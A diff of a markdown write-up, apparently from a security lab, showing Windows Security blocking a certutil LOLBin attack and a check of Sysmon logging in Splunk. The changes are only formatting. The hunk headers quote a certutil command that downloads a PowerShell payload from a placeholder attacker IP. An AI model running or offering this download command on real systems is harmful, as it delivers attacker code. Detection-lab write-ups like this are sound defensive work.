@@ -76,7 +76,11 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 **Results:**
 ![Certutil Abuse Blocked by Windows Security](../images/RDP-window-cmd-attempt.png)
 * This shows that the command was **blocked by Windows Security**, recognizing the attack, and replying `Access is Denied`
+
 * **Windows Security Notification sent right after attack command:**
+
+<br>
+
 ![Windows Security Notification of LOLBin Abuse](../images/windows-security-notification.png)
 * Reads **Threats found** 
 
@@ -91,6 +95,8 @@ certutil.exe -urlcache -split -f http://<Attacker_IP>:8080/update.ps1 payload.ps
 * This reads **"The program is dangerous and executes commmands from an attacker"**
 * Also states that the **status of the attack** is `Removed`
 * Reveals the entire **LOLBin Abuse command**
+
+<br><br>
 
 ### Checking if Sysmon logged this Attempt in Splunk:
 
